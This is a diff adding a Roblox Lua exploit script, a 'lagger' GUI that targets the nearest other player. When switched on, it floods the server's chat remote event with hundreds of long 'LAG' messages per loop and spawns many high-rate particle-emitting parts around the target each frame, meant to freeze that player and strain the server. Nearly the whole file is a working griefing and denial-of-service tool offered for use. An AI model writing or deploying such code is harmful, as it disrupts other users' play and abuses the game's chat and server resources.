@@ -1,0 +1,117 @@
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local TweenService = game:GetService("TweenService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local lagTarget = nil
+local lagActive = false
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Parent = playerGui
+screenGui.Name = "LaggerGUI"
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 200, 0, 80)
+frame.Position = UDim2.new(0, 10, 0, 10)
+frame.BackgroundColor3 = Color3.new(0,0,0)
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 10)
+corner.Parent = frame
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1,0,0.4,0)
+title.BackgroundTransparency = 1
+title.Text = "LAGGER TARGET"
+title.TextColor3 = Color3.new(1,0,0)
+title.TextScaled = true
+title.Font = Enum.Font.SourceSansBold
+title.Parent = frame
+
+local toggleBtn = Instance.new("TextButton")
+toggleBtn.Size = UDim2.new(1,0,0.6,0)
+toggleBtn.Position = UDim2.new(0,0,0.4,0)
+toggleBtn.BackgroundColor3 = Color3.new(0.2,0.8,0.2)
+toggleBtn.Text = "OFF - Press ON"
+toggleBtn.TextColor3 = Color3.new(1,1,1)
+toggleBtn.TextScaled = true
+toggleBtn.Font = Enum.Font.SourceSans
+toggleBtn.Parent = frame
+
+local cornerBtn = Instance.new("UICorner")
+cornerBtn.CornerRadius = UDim.new(0, 8)
+cornerBtn.Parent = toggleBtn
+
+local function findTarget()
+    local closest, dist = nil, 50
+    if player.Character and player.Character:FindFirstChild("HumanoidRootPart") then
+        for _, p in pairs(Players:GetPlayers()) do
+            if p ~= player and p.Character and p.Character:FindFirstChild("HumanoidRootPart") then
+                local d = (p.Character.HumanoidRootPart.Position - player.Character.HumanoidRootPart.Position).Magnitude
+                if d < dist then closest = p; dist = d end
+            end
+        end
+    end
+    lagTarget = closest
+    title.Text = closest and "TARGET: " .. closest.Name or "No Target"
+    return closest
+end
+
+local lagThread = nil
+local function startLag()
+    if lagThread then return end
+    lagThread = spawn(function()
+        while lagActive and lagTarget and lagTarget.Character do
+            local char = lagTarget.Character
+            for i = 1, 800 do
+                pcall(function()
+                    ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer(("LAG"):rep(300))
+                end)
+            end
+            for i = 1, 150 do
+                local part = Instance.new("Part")
+                part.Parent = workspace
+                part.Position = char.HumanoidRootPart.Position + Vector3.new(math.random(-5,5), 5, math.random(-5,5))
+                part.Size = Vector3.new(0.1,0.1,0.1)
+                part.Material = Enum.Material.Neon
+                part.BrickColor = BrickColor.new("Bright red")
+                local att = Instance.new("Attachment", part)
+                local pe = Instance.new("ParticleEmitter", att)
+                pe.Rate = 60000
+                pe.Lifetime = NumberRange.new(0.01, 0.1)
+                game:GetService("Debris"):AddItem(part, 0.3)
+            end
+            RunService.Heartbeat:Wait()
+        end
+        lagThread = nil
+    end)
+end
+
+toggleBtn.MouseButton1Click:Connect(function()
+    lagActive = not lagActive
+    findTarget()
+    if lagActive and lagTarget then
+        startLag()
+        toggleBtn.Text = "ON - FREEZE " .. lagTarget.Name
+        toggleBtn.BackgroundColor3 = Color3.new(0.8,0.2,0.2)
+        TweenService:Create(frame, TweenInfo.new(0.2), {Size = UDim2.new(0, 220, 0, 90)}):Play()
+    else
+        lagActive = false
+        toggleBtn.Text = "OFF - Find Target"
+        toggleBtn.BackgroundColor3 = Color3.new(0.2,0.8,0.2)
+        TweenService:Create(frame, TweenInfo.new(0.2), {Size = UDim2.new(0, 200, 0, 80)}):Play()
+    end
+end)
+
+spawn(function()
+    while wait(1) do
+        if not lagActive then findTarget() end
+    end
+end)
+
+print("LAGGER LOADED - GUI top-left, click ON near player")
